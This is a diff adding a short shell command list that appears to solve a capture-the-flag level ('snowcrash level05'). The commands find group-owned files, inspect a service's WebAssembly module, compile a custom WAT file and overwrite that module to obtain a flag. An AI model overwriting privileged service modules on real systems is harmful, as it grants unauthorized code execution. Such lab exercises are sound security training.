@@ -1,0 +1,10 @@
+id
+find / -type f -group metaverse 2>/dev/null
+file /opt/snowcrash/level05/metaverse.wasm
+ls -l /opt/snowcrash/level05/metaverse.wasm
+systemctl list-unit-files --type=service | grep -Ei 'metaverse|wasm'
+systemctl cat metaverse.service
+nano /tmp/flag05.wat
+wat2wasm /tmp/flag05.wat -o /tmp/flag05.wasm
+cp /tmp/flag05.wasm /opt/snowcrash/level05/metaverse.wasm
+cat tmp/flag05_result
